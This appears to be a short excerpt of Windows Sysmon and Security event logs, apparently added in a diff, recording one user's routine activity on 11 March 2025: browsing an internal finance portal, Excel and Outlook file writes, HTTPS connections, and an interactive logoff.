+2025-03-11 17:01:54.061,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 17:02:41.926,Sysmon,1,process_create,,"""C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe"" https://portal.samudra.local/finance/rekon",explorer.exe,,
+2025-03-11 17:03:55.049,Sysmon,1,process_create,,C:\Windows\System32\SearchProtocolHost.exe,explorer.exe,,
+2025-03-11 17:05:56.896,Sysmon,3,network_connect,,C:\Windows\System32\svchost.exe,,23.56.214.44,port=443
+2025-03-11 17:06:14.143,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 17:07:58.061,Sysmon,3,network_connect,,C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe,,52.97.146.162,port=443
+2025-03-11 17:08:11.824,Sysmon,11,file_create,,EXCEL.EXE,,,C:\Users\aris.pramudya\Documents\Rekon\~$rekon_0311.xlsx
+2025-03-11 17:09:46.403,Sysmon,11,file_create,,OUTLOOK.EXE,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Outlook\ cache.dat
+2025-03-11 17:10:42.278,Sysmon,11,file_create,,msedge.exe,,,C:\Users\aris.pramudya\AppData\Local\Microsoft\Windows\INetCache\00_01.dat
+2025-03-11 17:12:49.120,Security,4634,logoff,Logon Type 2 (Interactive),,,,
